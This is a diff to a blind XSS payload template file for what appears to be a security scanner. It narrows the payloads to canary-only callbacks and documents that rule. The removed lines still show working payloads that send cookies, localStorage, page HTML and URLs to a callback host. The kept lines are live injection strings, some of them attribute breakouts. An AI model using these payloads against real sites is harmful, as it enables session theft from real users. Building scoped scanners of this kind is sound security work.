@@ -1,25 +1,25 @@
 # Blind/OOB XSS Payloads
 # {{CALLBACK}} = callback URL, {{CANARY}} = unique token
+#
+# A blind payload only proves that it ran: one callback to the run's OAST
+# host, carrying the canary (and so the run token), and nothing read from the
+# page or the visitor. No cookies, storage, page HTML, URL, domain or
+# navigator data, and no request to anywhere else. Stored payloads fire later
+# in real users' browsers. `blind_templates_only_prove_execution` in
+# src/payloads/store.rs enforces this.
 
 # === Image-Based Callbacks ===
 <img src="{{CALLBACK}}/c/{{CANARY}}">
 <img src=x onerror="new Image().src='{{CALLBACK}}/c/{{CANARY}}'">
-<img src=x onerror="(new Image).src='{{CALLBACK}}/c/{{CANARY}}?c='+document.cookie">
 
 # === Fetch-Based Callbacks ===
 <script>fetch('{{CALLBACK}}/c/{{CANARY}}')</script>
-<script>fetch('{{CALLBACK}}/c/{{CANARY}}?c='+document.cookie)</script>
-<script>fetch('{{CALLBACK}}/c/{{CANARY}}?d='+document.domain)</script>
-<script>fetch('{{CALLBACK}}/c/{{CANARY}}',{method:'POST',body:document.cookie})</script>
 
 # === XMLHttpRequest Callbacks ===
 <script>var x=new XMLHttpRequest();x.open('GET','{{CALLBACK}}/c/{{CANARY}}');x.send()</script>
-<script>var x=new XMLHttpRequest();x.open('GET','{{CALLBACK}}/c/{{CANARY}}?c='+document.cookie);x.send()</script>
 
 # === New Image Callbacks ===
 <script>new Image().src='{{CALLBACK}}/c/{{CANARY}}'</script>
-<script>new Image().src='{{CALLBACK}}/c/{{CANARY}}?c='+encodeURIComponent(document.cookie)</script>
-<script>new Image().src='{{CALLBACK}}/c/{{CANARY}}?u='+encodeURIComponent(location.href)</script>
 
 # === Event Handler Callbacks ===
 <svg onload="fetch('{{CALLBACK}}/c/{{CANARY}}')">
@@ -43,18 +43,7 @@
 ' onfocus='fetch("{{CALLBACK}}/c/{{CANARY}}")' autofocus x='
 " onmouseover="fetch('{{CALLBACK}}/c/{{CANARY}}')" x="
 
-# === Data Exfiltration Variants ===
-<script>fetch('{{CALLBACK}}/c/{{CANARY}}?c='+document.cookie)</script>
-<script>fetch('{{CALLBACK}}/c/{{CANARY}}?l='+btoa(document.body.innerHTML.substring(0,500)))</script>
-<script>fetch('{{CALLBACK}}/c/{{CANARY}}?ls='+btoa(JSON.stringify(localStorage)))</script>
-
-# === WebSocket Callback ===
-<script>new WebSocket('ws://'+location.host).onerror=function(){fetch('{{CALLBACK}}/c/{{CANARY}}')}</script>
-
-# === Navigator.sendBeacon ===
-<script>navigator.sendBeacon('{{CALLBACK}}/c/{{CANARY}}',document.cookie)</script>
-
-# === CSS-Based Exfiltration ===
+# === CSS-Based Callbacks ===
 <style>@import url('{{CALLBACK}}/c/{{CANARY}}')</style>
 <link rel=stylesheet href='{{CALLBACK}}/c/{{CANARY}}'>
 
